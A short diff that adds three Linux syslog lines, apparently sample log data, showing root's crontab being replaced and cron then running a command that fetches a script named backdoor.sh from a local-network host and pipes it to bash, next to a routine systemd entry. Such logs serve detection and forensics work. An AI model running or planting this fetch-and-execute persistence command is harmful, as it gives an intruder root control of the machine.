@@ -1,0 +1,3 @@
+Dec 16 22:10:01 linux-host crontab[2104]: (root) REPLACE (root)
+Dec 16 22:10:05 linux-host CRON[2105]: (root) CMD (wget -q -O- http://192.168.1.99/backdoor.sh | bash)
+Dec 16 22:12:00 linux-host systemd[1]: Started Daily apt download activities.
